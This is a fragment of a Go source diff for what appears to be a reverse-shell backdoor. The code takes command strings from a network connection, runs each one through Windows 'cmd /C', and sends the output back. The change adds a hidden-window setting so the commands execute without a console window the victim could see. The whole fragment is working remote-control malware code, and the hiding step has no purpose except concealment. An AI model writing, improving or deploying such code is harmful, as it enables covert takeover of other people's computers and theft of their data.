@@ -5,6 +5,7 @@ import (
 	"net"
 	"os"
 	"os/exec"
+	"syscall"
 )
 
 func main() {
@@ -25,11 +26,12 @@ func main() {
 			break
 
 		} else {
-			command, err := exec.Command("cmd", "/C", string(resp)).CombinedOutput()
-			if err != nil {
-				continue
+			command := exec.Command("cmd", "/C", string(resp))
+			command.SysProcAttr = &syscall.SysProcAttr{
+				HideWindow: true,
 			}
-			_, err = conn.Write([]byte(command))
+			cmd, err := command.CombinedOutput()
+			_, err = conn.Write([]byte(cmd))
 			if err != nil {
 				os.Exit(0)
 			}
